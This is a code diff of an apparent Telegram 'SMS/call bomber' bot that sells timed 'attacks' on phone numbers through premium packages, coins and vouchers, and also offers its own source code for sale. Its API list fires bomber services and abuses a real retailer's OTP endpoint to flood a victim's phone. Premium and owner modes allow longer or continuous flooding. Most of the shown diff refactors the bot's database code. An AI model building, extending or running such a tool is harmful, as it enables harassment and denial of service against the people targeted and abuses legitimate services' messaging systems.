@@ -1,6 +1,7 @@
 import asyncio
 import aiohttp
 import io
+import json
 import logging
 import os
 import random
@@ -14,7 +15,6 @@ from telegram import (
     InlineKeyboardMarkup,
     ReplyKeyboardMarkup,
     KeyboardButton,
-    InputFile,
 )
 from telegram.ext import (
     Application,
@@ -37,19 +37,19 @@ ADMIN_ID = int(os.getenv("ADMIN_ID"))
 DB_NAME = os.getenv("DB_NAME", "stallion_premium.db")
 MAX_CONCURRENT_REQUESTS = int(os.getenv("MAX_CONCURRENT_REQUESTS", "50"))
 
-NORMAL_DURATION = 2
-PREMIUM_MAX_DURATION = 60          # ⏱ Premium: 1 hour max
-OWNER_MAX_DURATION = 1440          # 👑 Owner: 24 hours max
-REFERRAL_REWARD_HOURS = 1
-NORMAL_API_POWER_RATIO = 0.5
+NORMAL_DURATION = 2           # Minutes max for normal users
+PREMIUM_DURATION = 60         # 1 HOUR max for premium users (changed from 1440)
+REFERRAL_REWARD_HOURS = 1     # 1 hour premium per completed referral
+NORMAL_API_POWER_RATIO = 0.5  # 50% API power for normal users; 100% for premium
 
 # 🪙 COIN SYSTEM
-COIN_COST_PER_MINUTE = 5
-DAILY_GIFT_COINS = 20
+COIN_COST_PER_MINUTE = 5      # Normal users pay 5 coins per attack minute
+DAILY_GIFT_COINS = 20         # Once per calendar day per user
 
-# 🛠 Admin contact
+# 🛠️ ADMIN CONTACT (used everywhere)
 ADMIN_CONTACT = "@STALLIONAdminBot"
 
+# 🎨 LOGGING SETUP
 logging.basicConfig(
     format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
     level=logging.INFO,
@@ -57,24 +57,27 @@ logging.basicConfig(
 logger = logging.getLogger(__name__)
 
 # ==========================================
-# 🎨 SETTINGS DEFAULTS (Admin editable)
+# 📦 PURCHASE CATALOG (prices configurable by admin)
 # ==========================================
-DEFAULT_SETTINGS = {
-    "maintenance_mode": "0",
-    "maintenance_msg": "🛠 <b>Bot is under maintenance.</b>\nPlease try again later.\n\n📩 Contact: " + ADMIN_CONTACT,
-    "premium_200_enabled": "1",
-    "premium_300_enabled": "0",
-    "price_10day": "₹50",
-    "price_30day": "₹150",
-    "price_365day": "₹500",
-    "price_bot_src": "₹2000",
+PURCHASE_CATALOG = {
+    "pkg_10":  {"name": "🔥 10 Days Storm",          "default_price": "₹50",   "days": 10},
+    "pkg_30":  {"name": "⚡ 30 Days Nuclear",         "default_price": "₹150",  "days": 30},
+    "pkg_365": {"name": "☢️ 365 Days Atomic",         "default_price": "₹500",  "days": 365},
+    "src":     {"name": "💻 Buy This Bot Source Code", "default_price": "₹2000", "days": 0},
+}
+
+# Backwards-compat alias (some code still uses PREMIUM_PACKAGES)
+PREMIUM_PACKAGES = {
+    "10":  {"days": 10,  "price": "₹50",  "name": "🔥 10 Days Storm"},
+    "30":  {"days": 30,  "price": "₹150", "name": "⚡ 30 Days Nuclear"},
+    "365": {"days": 365, "price": "₹500", "name": "☢️ 365 Days Atomic"},
 }
 
 # ==========================================
-# 🚀 API POOL (Add your APIs below)
+# 🚀 API POOL
 # ==========================================
 ALL_APIS = [
-        {"name": "🔥 FreeFire Bomber", "url": lambda p, d: f"https://freefire-api.ct.ws/bomber4.php?phone={p}&duration={d}", "method": "GET"},
+         {"name": "🔥 FreeFire Bomber", "url": lambda p, d: f"https://freefire-api.ct.ws/bomber4.php?phone={p}&duration={d}", "method": "GET"},
     {"name": "📞 Call Bomber API", "url": lambda p, d: f"https://call-bomber-50k3t8a6r-rohit-harshes-projects.vercel.app/bomb?number={p}", "method": "GET"},
     {"name": "💥 Bomberr API", "url": lambda p, d: f"https://bomberr.onrender.com/num={p}", "method": "GET"},
     {"name": "👓 Lenskart BLAST", "url": lambda p, d: "https://api-gateway.juno.lenskart.com/v3/customers/sendOtp", "method": "POST", "data": lambda p, d: f'{{"phoneCode":"+91","telephone":"{p}"}}'},
@@ -1488,7 +1491,7 @@ ALL_APIS = [
 ]
 
 # ==========================================
-# ⚡ POWER MODES
+# ⚡ POWER MODES (VIP + Owner)
 # ==========================================
 POWER_MODES = {
     "100": {
@@ -1513,7 +1516,7 @@ POWER_MODES = {
         "owner_only": False,
     },
     "max": {
-        "label": "🔥 OWNER MAX (Continuous 24h)",
+        "label": "🔥 OWNER MAX (Continuous)",
         "mult": 3,
         "no_sleep": True,
         "vip_only": True,
@@ -1534,32 +1537,33 @@ class Database:
         self.db_path = db_path
         self.conn = sqlite3.connect(db_path, check_same_thread=False)
         self.conn.row_factory = sqlite3.Row
-        # WAL mode for better concurrency
-        try:
-            self.conn.execute("PRAGMA journal_mode=WAL")
-            self.conn.execute("PRAGMA synchronous=NORMAL")
-        except Exception:
-            pass
         self.create_tables()
 
     def _commit_and_sync(self, reason: str, immediate: bool = False):
         self.conn.commit()
         sync_prefixes = (
-            "grant_premium:", "revoke_premium:", "ban_status:",
-            "protect_number:", "unprotect_number:",
-            "add_channel:", "remove_channel:",
-            "voucher_create:", "voucher_delete:", "voucher_redeem:",
-            "coin_add:", "coin_deduct:", "daily_gift:",
-            "setting:", "maintenance:", "power_toggle:",
+            "grant_premium:",
+            "revoke_premium:",
+            "ban_status:",
+            "protect_number:",
+            "unprotect_number:",
+            "add_channel:",
+            "remove_channel:",
+            "voucher_create:",
+            "voucher_delete:",
+            "voucher_redeem:",
+            "coin_add:",
+            "coin_deduct:",
+            "daily_gift:",
+            "setting:",
+            "power_modes:",
         )
         if reason.startswith(sync_prefixes):
-            try:
-                hosting.mark_admin_change(reason)
-            except Exception:
-                pass
+            hosting.mark_admin_change(reason)
 
     def create_tables(self):
         cursor = self.conn.cursor()
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS users (
                 user_id INTEGER PRIMARY KEY,
@@ -1574,9 +1578,11 @@ class Database:
                 daily_attack_date TEXT,
                 coins INTEGER DEFAULT 0,
                 last_daily_gift TEXT,
+                allowed_power_modes TEXT DEFAULT '100',
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS protected_numbers (
                 phone TEXT PRIMARY KEY,
@@ -1585,6 +1591,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS force_channels (
                 id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -1594,6 +1601,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS activity_logs (
                 id INTEGER PRIMARY KEY AUTOINCREMENT,
@@ -1603,6 +1611,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS vouchers (
                 code TEXT PRIMARY KEY,
@@ -1613,6 +1622,7 @@ class Database:
                 created_at DATETIME DEFAULT CURRENT_TIMESTAMP
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS voucher_redemptions (
                 voucher_code TEXT NOT NULL,
@@ -1621,31 +1631,22 @@ class Database:
                 PRIMARY KEY (voucher_code, user_id)
             )
         """)
+
         cursor.execute("""
             CREATE TABLE IF NOT EXISTS settings (
                 key TEXT PRIMARY KEY,
                 value TEXT
             )
         """)
-        cursor.execute("""
-            CREATE TABLE IF NOT EXISTS api_status (
-                name TEXT PRIMARY KEY,
-                url TEXT,
-                working INTEGER DEFAULT 0,
-                status_code INTEGER,
-                error TEXT,
-                latency_ms INTEGER,
-                checked_at DATETIME DEFAULT CURRENT_TIMESTAMP
-            )
-        """)
+
         self._ensure_columns()
-        self._seed_settings()
         self.conn.commit()
 
     def _ensure_columns(self):
         cursor = self.conn.cursor()
         cursor.execute("PRAGMA table_info(users)")
         existing = {row["name"] for row in cursor.fetchall()}
+
         migrations = {
             "first_name": "TEXT",
             "is_banned": "INTEGER DEFAULT 0",
@@ -1655,36 +1656,44 @@ class Database:
             "daily_attack_date": "TEXT",
             "coins": "INTEGER DEFAULT 0",
             "last_daily_gift": "TEXT",
+            "allowed_power_modes": "TEXT DEFAULT '100'",
         }
         for col, col_type in migrations.items():
             if col not in existing:
                 cursor.execute(f"ALTER TABLE users ADD COLUMN {col} {col_type}")
 
-    def _seed_settings(self):
-        cursor = self.conn.cursor()
-        for k, v in DEFAULT_SETTINGS.items():
-            cursor.execute("INSERT OR IGNORE INTO settings (key, value) VALUES (?, ?)", (k, v))
-
-    # ============ SETTINGS ============
-    def get_setting(self, key: str, default: str = "") -> str:
+    # ---------- SETTINGS ----------
+    def get_setting(self, key: str, default=None):
         cursor = self.conn.cursor()
         cursor.execute("SELECT value FROM settings WHERE key = ?", (key,))
         row = cursor.fetchone()
         return row["value"] if row else default
 
-    def set_setting(self, key: str, value: str):
+    def set_setting(self, key: str, value):
         cursor = self.conn.cursor()
-        cursor.execute("INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)", (key, str(value)))
-        self._commit_and_sync(f"setting:{key}={value}", immediate=True)
+        cursor.execute(
+            "INSERT OR REPLACE INTO settings (key, value) VALUES (?, ?)",
+            (key, str(value)),
+        )
+        self._commit_and_sync(f"setting:{key}:{value}", immediate=True)
 
     def is_maintenance(self) -> bool:
         return self.get_setting("maintenance_mode", "0") == "1"
 
-    def set_maintenance(self, on: bool):
-        self.set_setting("maintenance_mode", "1" if on else "0")
+    def set_maintenance(self, enabled: bool):
+        self.set_setting("maintenance_mode", "1" if enabled else "0")
+        self.log_activity(ADMIN_ID, "MAINTENANCE", f"enabled={enabled}")
 
-    # ============ LOGS ============
-    def log_activity(self, user_id, action, details="", immediate_sync=False):
+    def get_price(self, item_key: str) -> str:
+        default = PURCHASE_CATALOG.get(item_key, {}).get("default_price", "N/A")
+        return self.get_setting(f"price_{item_key}", default)
+
+    def set_price(self, item_key: str, price: str):
+        self.set_setting(f"price_{item_key}", price)
+        self.log_activity(ADMIN_ID, "PRICE_UPDATED", f"{item_key} = {price}")
+
+    # ---------- LOGS ----------
+    def log_activity(self, user_id, action: str, details: str = "", immediate_sync: bool = False):
         cursor = self.conn.cursor()
         cursor.execute(
             "INSERT INTO activity_logs (user_id, action, details) VALUES (?, ?, ?)",
@@ -1692,36 +1701,41 @@ class Database:
         )
         self.conn.commit()
         if immediate_sync:
-            try:
-                hosting.mark_admin_change(f"log:{action}")
-            except Exception:
-                pass
+            hosting.mark_admin_change(f"log:{action}")
 
-    def get_recent_logs(self, limit=20):
+    def get_recent_logs(self, limit: int = 20):
         cursor = self.conn.cursor()
-        cursor.execute("SELECT * FROM activity_logs ORDER BY id DESC LIMIT ?", (limit,))
+        cursor.execute(
+            "SELECT * FROM activity_logs ORDER BY id DESC LIMIT ?",
+            (limit,),
+        )
         return cursor.fetchall()
 
-    # ============ USERS ============
-    def add_user(self, user_id, username, first_name="", referrer_id=None):
+    # ---------- USERS ----------
+    def add_user(self, user_id: int, username: str | None, first_name: str | None = "", referrer_id: int | None = None):
         cursor = self.conn.cursor()
-        cursor.execute("SELECT user_id FROM users WHERE user_id = ?", (user_id,))
+        cursor.execute("SELECT user_id, referred_by FROM users WHERE user_id = ?", (user_id,))
         existing = cursor.fetchone()
         today_str = datetime.now().strftime("%Y-%m-%d")
+
         if existing is None:
             valid_referrer = None
             if referrer_id and referrer_id != user_id:
                 cursor.execute("SELECT user_id FROM users WHERE user_id = ?", (referrer_id,))
                 if cursor.fetchone():
                     valid_referrer = referrer_id
+
             cursor.execute(
-                """INSERT INTO users (user_id, username, first_name, referred_by,
-                   daily_attacks, daily_attack_date, coins)
-                   VALUES (?, ?, ?, ?, 0, ?, 0)""",
+                """
+                INSERT INTO users (
+                    user_id, username, first_name, referred_by, daily_attacks, daily_attack_date, coins, allowed_power_modes
+                ) VALUES (?, ?, ?, ?, 0, ?, 0, '100')
+                """,
                 (user_id, username, first_name or "", valid_referrer, today_str),
             )
-            self._commit_and_sync(f"new_user:{user_id}")
+            self._commit_and_sync(f"new_user:{user_id}", immediate=False)
             self.log_activity(user_id, "NEW_USER", f"@{username or 'none'} ({first_name or ''})")
+
             if valid_referrer:
                 return self._process_referral(valid_referrer, user_id)
         else:
@@ -1732,27 +1746,32 @@ class Database:
             self.conn.commit()
         return None
 
-    def _process_referral(self, referrer_id, referred_user_id):
+    def _process_referral(self, referrer_id: int, referred_user_id: int):
         cursor = self.conn.cursor()
         cursor.execute("SELECT premium_expiry, referral_count FROM users WHERE user_id = ?", (referrer_id,))
         row = cursor.fetchone()
         if not row:
             return None
+
         now = datetime.now()
         current_expiry = self._parse_dt(row["premium_expiry"])
         base_time = current_expiry if (current_expiry and current_expiry > now) else now
         new_expiry = base_time + timedelta(hours=REFERRAL_REWARD_HOURS)
         new_ref_count = (row["referral_count"] or 0) + 1
+
         cursor.execute(
             "UPDATE users SET premium_expiry = ?, referral_count = ? WHERE user_id = ?",
             (new_expiry.isoformat(), new_ref_count, referrer_id),
         )
         self._commit_and_sync(f"referral:{referrer_id}", immediate=True)
-        self.log_activity(referrer_id, "REFERRAL_REWARD",
-                          f"Referred user {referred_user_id} (+{REFERRAL_REWARD_HOURS}h premium)")
+        self.log_activity(
+            referrer_id,
+            "REFERRAL_REWARD",
+            f"Referred user {referred_user_id} (+{REFERRAL_REWARD_HOURS}h premium)",
+        )
         return {"referrer_id": referrer_id, "new_expiry": new_expiry, "referral_count": new_ref_count}
 
-    def get_user(self, user_id):
+    def get_user(self, user_id: int):
         cursor = self.conn.cursor()
         cursor.execute("SELECT * FROM users WHERE user_id = ?", (user_id,))
         return cursor.fetchone()
@@ -1764,14 +1783,15 @@ class Database:
 
     def get_banned_users(self):
         cursor = self.conn.cursor()
-        cursor.execute("SELECT user_id, username, first_name FROM users WHERE is_banned = 1")
+        cursor.execute("SELECT user_id, username, first_name FROM users WHERE is_banned = 1 ORDER BY user_id")
         return cursor.fetchall()
 
     def get_premium_users(self):
         cursor = self.conn.cursor()
         now_iso = datetime.now().isoformat()
         cursor.execute(
-            "SELECT user_id, username, first_name, premium_expiry FROM users WHERE premium_expiry IS NOT NULL AND premium_expiry > ?",
+            "SELECT user_id, username, first_name, premium_expiry FROM users "
+            "WHERE premium_expiry IS NOT NULL AND premium_expiry > ? ORDER BY premium_expiry",
             (now_iso,),
         )
         return cursor.fetchall()
@@ -1785,16 +1805,22 @@ class Database:
         channels_count = cursor.execute("SELECT COUNT(*) FROM force_channels").fetchone()[0]
         total_coins = cursor.execute("SELECT COALESCE(SUM(coins), 0) FROM users").fetchone()[0]
         voucher_count = cursor.execute("SELECT COUNT(*) FROM vouchers").fetchone()[0]
+
         now_iso = datetime.now().isoformat()
         active_premium = cursor.execute(
             "SELECT COUNT(*) FROM users WHERE premium_expiry IS NOT NULL AND premium_expiry > ?",
             (now_iso,),
         ).fetchone()[0]
+
         return {
-            "total_users": total_users, "active_premium": active_premium,
-            "banned_users": banned_users, "total_attacks": total_attacks,
-            "protected_count": protected_count, "channels_count": channels_count,
-            "total_coins": total_coins, "voucher_count": voucher_count,
+            "total_users": total_users,
+            "active_premium": active_premium,
+            "banned_users": banned_users,
+            "total_attacks": total_attacks,
+            "protected_count": protected_count,
+            "channels_count": channels_count,
+            "total_coins": total_coins,
+            "voucher_count": voucher_count,
         }
 
     @staticmethod
@@ -1808,7 +1834,7 @@ class Database:
         except ValueError:
             return None
 
-    def set_premium_days(self, user_id, days, extend=False):
+    def set_premium_days(self, user_id: int, days: int, extend: bool = False):
         cursor = self.conn.cursor()
         cursor.execute("SELECT premium_expiry FROM users WHERE user_id = ?", (user_id,))
         row = cursor.fetchone()
@@ -1817,25 +1843,28 @@ class Database:
             current_expiry = None
         else:
             current_expiry = self._parse_dt(row["premium_expiry"])
+
         now = datetime.now()
         if extend and current_expiry and current_expiry > now:
             expiry = current_expiry + timedelta(days=days)
         else:
             expiry = now + timedelta(days=days)
-        cursor.execute("UPDATE users SET premium_expiry = ? WHERE user_id = ?",
-                       (expiry.isoformat(), user_id))
+
+        cursor.execute(
+            "UPDATE users SET premium_expiry = ? WHERE user_id = ?",
+            (expiry.isoformat(), user_id),
+        )
         self._commit_and_sync(f"grant_premium:{user_id}:{days}d", immediate=True)
-        self.log_activity(user_id, "PREMIUM_GRANTED",
-                          f"{days} days -> {expiry.strftime('%Y-%m-%d %H:%M')}")
+        self.log_activity(user_id, "PREMIUM_GRANTED", f"{days} days -> {expiry.strftime('%Y-%m-%d %H:%M')}")
         return expiry
 
-    def revoke_premium(self, user_id):
+    def revoke_premium(self, user_id: int):
         cursor = self.conn.cursor()
         cursor.execute("UPDATE users SET premium_expiry = NULL WHERE user_id = ?", (user_id,))
         self._commit_and_sync(f"revoke_premium:{user_id}", immediate=True)
         self.log_activity(user_id, "PREMIUM_REVOKED", "Access removed by admin")
 
-    def get_premium_expiry(self, user_id):
+    def get_premium_expiry(self, user_id: int):
         row = self.get_user(user_id)
         if not row:
             return None
@@ -1844,36 +1873,69 @@ class Database:
             return exp
         return None
 
-    def is_premium(self, user_id):
+    def is_premium(self, user_id: int) -> bool:
         return self.get_premium_expiry(user_id) is not None
 
-    def set_ban_status(self, user_id, banned):
+    def set_ban_status(self, user_id: int, banned: bool):
         cursor = self.conn.cursor()
         cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        cursor.execute("UPDATE users SET is_banned = ? WHERE user_id = ?",
-                       (1 if banned else 0, user_id))
+        cursor.execute(
+            "UPDATE users SET is_banned = ? WHERE user_id = ?",
+            (1 if banned else 0, user_id),
+        )
         self._commit_and_sync(f"ban_status:{user_id}:{banned}", immediate=True)
         self.log_activity(user_id, "USER_BANNED" if banned else "USER_UNBANNED", f"status={banned}")
 
-    def is_banned(self, user_id):
+    def is_banned(self, user_id: int) -> bool:
         row = self.get_user(user_id)
         return bool(row and row["is_banned"] == 1)
 
-    # ============ COINS ============
-    def get_coins(self, user_id):
+    # ---------- POWER MODES PER USER ----------
+    def get_allowed_power_modes(self, user_id: int) -> list:
         row = self.get_user(user_id)
-        return int(row["coins"] or 0) if row else 0
+        if not row:
+            return ["100"]
+        modes_raw = row["allowed_power_modes"] if "allowed_power_modes" in row.keys() else "100"
+        if not modes_raw:
+            return ["100"]
+        modes = [m.strip() for m in str(modes_raw).split(",") if m.strip()]
+        # Always ensure 100 is present
+        if "100" not in modes:
+            modes.insert(0, "100")
+        return modes
 
-    def add_coins(self, user_id, amount, reason="coin_add"):
+    def set_allowed_power_modes(self, user_id: int, modes: list):
+        clean = [m for m in modes if m in POWER_MODES and m != "max"]
+        if "100" not in clean:
+            clean.insert(0, "100")
         cursor = self.conn.cursor()
         cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
-        cursor.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
-                       (amount, user_id))
+        cursor.execute(
+            "UPDATE users SET allowed_power_modes = ? WHERE user_id = ?",
+            (",".join(clean), user_id),
+        )
+        self._commit_and_sync(f"power_modes:{user_id}:{','.join(clean)}", immediate=True)
+        self.log_activity(user_id, "POWER_MODES_SET", ",".join(clean))
+
+    # ---------- COINS ----------
+    def get_coins(self, user_id: int) -> int:
+        row = self.get_user(user_id)
+        if not row:
+            return 0
+        return int(row["coins"] or 0)
+
+    def add_coins(self, user_id: int, amount: int, reason: str = "coin_add") -> int:
+        cursor = self.conn.cursor()
+        cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+            (amount, user_id),
+        )
         self._commit_and_sync(f"{reason}:{user_id}:{amount}", immediate=True)
         self.log_activity(user_id, "COINS_ADDED", f"+{amount} ({reason})")
         return self.get_coins(user_id)
 
-    def deduct_coins(self, user_id, amount):
+    def deduct_coins(self, user_id: int, amount: int) -> bool:
         cursor = self.conn.cursor()
         cursor.execute("SELECT coins FROM users WHERE user_id = ?", (user_id,))
         row = cursor.fetchone()
@@ -1890,15 +1952,15 @@ class Database:
         self.log_activity(user_id, "COINS_DEDUCTED", f"-{amount}")
         return True
 
-    # ============ DAILY GIFT ============
-    def can_claim_daily_gift(self, user_id):
+    # ---------- DAILY GIFT ----------
+    def can_claim_daily_gift(self, user_id: int) -> bool:
         row = self.get_user(user_id)
         if not row:
             return True
         today = datetime.now().strftime("%Y-%m-%d")
         return row["last_daily_gift"] != today
 
-    def claim_daily_gift(self, user_id, amount=DAILY_GIFT_COINS):
+    def claim_daily_gift(self, user_id: int, amount: int = DAILY_GIFT_COINS) -> int:
         cursor = self.conn.cursor()
         today = datetime.now().strftime("%Y-%m-%d")
         cursor.execute("INSERT OR IGNORE INTO users (user_id) VALUES (?)", (user_id,))
@@ -1910,8 +1972,8 @@ class Database:
         self.log_activity(user_id, "DAILY_GIFT_CLAIMED", f"+{amount} coins")
         return self.get_coins(user_id)
 
-    # ============ VOUCHERS ============
-    def create_voucher(self, coins, uses, expiry_date, admin_id):
+    # ---------- VOUCHERS ----------
+    def create_voucher(self, coins: int, uses: int, expiry_date, admin_id: int):
         cursor = self.conn.cursor()
         for _ in range(10):
             code = generate_voucher_code()
@@ -1927,19 +1989,21 @@ class Database:
                 continue
         return None
 
-    def get_voucher(self, code):
+    def get_voucher(self, code: str):
         code = code.strip().upper()
         cursor = self.conn.cursor()
         cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
         return cursor.fetchone()
 
-    def redeem_voucher(self, code, user_id):
+    def redeem_voucher(self, code: str, user_id: int) -> dict:
         code = code.strip().upper()
         cursor = self.conn.cursor()
+
         cursor.execute("SELECT * FROM vouchers WHERE code = ?", (code,))
         v = cursor.fetchone()
         if not v:
             return {"error": "not_found"}
+
         if v["expiry_date"]:
             try:
                 exp = datetime.fromisoformat(v["expiry_date"])
@@ -1947,26 +2011,38 @@ class Database:
                     return {"error": "expired"}
             except ValueError:
                 pass
+
         if int(v["uses_left"] or 0) <= 0:
             return {"error": "used_up"}
-        cursor.execute("SELECT 1 FROM voucher_redemptions WHERE voucher_code = ? AND user_id = ?",
-                       (code, user_id))
+
+        cursor.execute(
+            "SELECT 1 FROM voucher_redemptions WHERE voucher_code = ? AND user_id = ?",
+            (code, user_id),
+        )
         if cursor.fetchone():
             return {"error": "already_redeemed"}
-        cursor.execute("UPDATE vouchers SET uses_left = uses_left - 1 WHERE code = ? AND uses_left > 0",
-                       (code,))
+
+        cursor.execute(
+            "UPDATE vouchers SET uses_left = uses_left - 1 WHERE code = ? AND uses_left > 0",
+            (code,),
+        )
         if cursor.rowcount == 0:
             self.conn.rollback()
             return {"error": "used_up"}
-        cursor.execute("INSERT INTO voucher_redemptions (voucher_code, user_id) VALUES (?, ?)",
-                       (code, user_id))
-        cursor.execute("UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
-                       (v["coins"], user_id))
+
+        cursor.execute(
+            "INSERT INTO voucher_redemptions (voucher_code, user_id) VALUES (?, ?)",
+            (code, user_id),
+        )
+        cursor.execute(
+            "UPDATE users SET coins = COALESCE(coins, 0) + ? WHERE user_id = ?",
+            (v["coins"], user_id),
+        )
         self._commit_and_sync(f"voucher_redeem:{code}:{user_id}:{v['coins']}", immediate=True)
         self.log_activity(user_id, "VOUCHER_REDEEMED", f"code={code} coins={v['coins']}")
         return {"success": True, "coins": int(v["coins"])}
 
-    def delete_voucher(self, code):
+    def delete_voucher(self, code: str) -> bool:
         code = code.strip().upper()
         cursor = self.conn.cursor()
         cursor.execute("DELETE FROM vouchers WHERE code = ?", (code,))
@@ -1983,8 +2059,8 @@ class Database:
         cursor.execute("SELECT * FROM vouchers ORDER BY created_at DESC")
         return cursor.fetchall()
 
-    # ============ PROTECTED NUMBERS ============
-    def protect_number(self, phone, admin_id, reason="Protected by Admin"):
+    # ---------- PROTECTED NUMBERS ----------
+    def protect_number(self, phone: str, admin_id: int, reason: str = "Protected by Admin"):
         cursor = self.conn.cursor()
         cursor.execute(
             "INSERT OR REPLACE INTO protected_numbers (phone, added_by, reason) VALUES (?, ?, ?)",
@@ -1993,7 +2069,7 @@ class Database:
         self._commit_and_sync(f"protect_number:{phone}", immediate=True)
         self.log_activity(admin_id, "NUMBER_PROTECTED", f"+91 {phone} ({reason})")
 
-    def unprotect_number(self, phone, admin_id):
+    def unprotect_number(self, phone: str, admin_id: int):
         cursor = self.conn.cursor()
         cursor.execute("DELETE FROM protected_numbers WHERE phone = ?", (phone,))
         deleted = cursor.rowcount > 0
@@ -2004,7 +2080,7 @@ class Database:
             self.conn.commit()
         return deleted
 
-    def is_number_protected(self, phone):
+    def is_number_protected(self, phone: str) -> bool:
         cursor = self.conn.cursor()
         cursor.execute("SELECT 1 FROM protected_numbers WHERE phone = ?", (phone,))
         return cursor.fetchone() is not None
@@ -2014,8 +2090,8 @@ class Database:
         cursor.execute("SELECT * FROM protected_numbers ORDER BY created_at DESC")
         return cursor.fetchall()
 
-    # ============ FORCE CHANNELS ============
-    def add_force_channel(self, chat_id, title="", invite_link=""):
+    # ---------- FORCE CHANNELS ----------
+    def add_force_channel(self, chat_id: str, title: str = "", invite_link: str = ""):
         cursor = self.conn.cursor()
         cursor.execute(
             "INSERT OR REPLACE INTO force_channels (chat_id, title, invite_link) VALUES (?, ?, ?)",
@@ -2024,7 +2100,7 @@ class Database:
         self._commit_and_sync(f"add_channel:{chat_id}", immediate=True)
         self.log_activity(ADMIN_ID, "FORCE_CHANNEL_ADD", f"{chat_id} ({title})")
 
-    def remove_force_channel(self, chat_id):
+    def remove_force_channel(self, chat_id: str):
         cursor = self.conn.cursor()
         cursor.execute("DELETE FROM force_channels WHERE chat_id = ?", (str(chat_id).strip(),))
         deleted = cursor.rowcount > 0
@@ -2040,332 +2116,186 @@ class Database:
         cursor.execute("SELECT * FROM force_channels ORDER BY id ASC")
         return cursor.fetchall()
 
-    # ============ ATTACK RECORDING ============
-    def record_attack_start(self, user_id, phone, duration, mode_label):
+    def record_attack_start(self, user_id: int, phone: str, duration: int, mode_label: str):
         today_str = datetime.now().strftime("%Y-%m-%d")
         cursor = self.conn.cursor()
         cursor.execute(
-            """UPDATE users SET total_attacks = COALESCE(total_attacks, 0) + 1,
-               daily_attacks = COALESCE(daily_attacks, 0) + 1,
-               daily_attack_date = ? WHERE user_id = ?""",
+            """
+            UPDATE users
+            SET total_attacks = COALESCE(total_attacks, 0) + 1,
+                daily_attacks = COALESCE(daily_attacks, 0) + 1,
+                daily_attack_date = ?
+            WHERE user_id = ?
+            """,
             (today_str, user_id),
         )
-        self._commit_and_sync(f"attack_start:{user_id}")
+        self._commit_and_sync(f"attack_start:{user_id}", immediate=False)
         self.log_activity(user_id, "ATTACK_STARTED", f"+91 {phone} | {duration}m | {mode_label}")
 
-    # ============ DB DUMP ============
-    def get_dump(self) -> str:
-        try:
-            return "\n".join(self.conn.iterdump())
-        except Exception as e:
-            return f"-- Dump failed: {e}"
+    # ---------- FULL TEXT EXPORT ----------
+    def export_to_text(self) -> str:
+        lines = []
+        sep = "=" * 72
+        lines.append(sep)
+        lines.append("STALLION PREMIUM BOT — DATABASE EXPORT")
+        lines.append(f"Generated : {datetime.now().strftime('%Y-%m-%d %H:%M:%S')}")
+        lines.append(f"DB File   : {self.db_path}")
+        lines.append(sep)
 
-    # ============ READABLE REPORT (for admin download) ============
-    def get_readable_dump(self) -> str:
-        sep = "═" * 62
-        sub = "─" * 62
-        out = []
-        now = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-
-        out.append(sep)
-        out.append("  📦 STALLION PREMIUM — DATABASE REPORT")
-        out.append(f"  🕒 Generated : {now}")
-        out.append(sep)
-        out.append("")
-
-        # ---------- SUMMARY ----------
         stats = self.get_stats()
-        out.append("📊 SUMMARY")
-        out.append(sub)
-        out.append(f"  👥 Total Users        : {stats['total_users']}")
-        out.append(f"  💎 Active Premium     : {stats['active_premium']}")
-        out.append(f"  🚫 Banned Users       : {stats['banned_users']}")
-        out.append(f"  🎯 Total Attacks      : {stats['total_attacks']}")
-        out.append(f"  🛡 Protected Numbers  : {stats['protected_count']}")
-        out.append(f"  📢 Force Channels     : {stats['channels_count']}")
-        out.append(f"  🪙 Total Coins        : {stats['total_coins']}")
-        out.append(f"  🎟 Total Vouchers     : {stats['voucher_count']}")
-        out.append("")
+        lines.append("\n[ SUMMARY ]")
+        for k, v in stats.items():
+            lines.append(f"  {k:22s} : {v}")
+        lines.append(f"  {'maintenance_mode':22s} : {'ON' if self.is_maintenance() else 'OFF'}")
 
-        cursor = self.conn.cursor()
+        # Settings
+        lines.append("\n\n[ SETTINGS ]")
+        for r in self.conn.execute("SELECT key, value FROM settings ORDER BY key").fetchall():
+            lines.append(f"  {r['key']:30s} = {r['value']}")
 
-        # ---------- SETTINGS ----------
-        cursor.execute("SELECT key, value FROM settings ORDER BY key")
-        srows = cursor.fetchall()
-        out.append("⚙️ SETTINGS")
-        out.append(sub)
-        if not srows:
-            out.append("  (none)")
-        for s in srows:
-            key = s["key"]
-            val = str(s["value"] or "")
-            if key == "maintenance_msg":
-                val = val.replace("\n", " / ")[:90] + ("…" if len(val) > 90 else "")
-            out.append(f"  {key:<24} = {val}")
-        out.append("")
-
-        # ---------- USERS ----------
-        cursor.execute("SELECT * FROM users ORDER BY created_at ASC")
-        users = cursor.fetchall()
-        out.append(f"👥 USERS ({len(users)} total)")
-        out.append(sub)
+        # Users
+        lines.append("\n\n[ USERS ]")
+        users = self.conn.execute("SELECT * FROM users ORDER BY user_id").fetchall()
         if not users:
-            out.append("  (no users)")
-        else:
-            for u in users[:500]:
-                exp = self._parse_dt(u["premium_expiry"])
-                if u["is_banned"]:
-                    plan = "BANNED"
-                elif exp and exp > datetime.now():
-                    plan = "PREMIUM"
-                else:
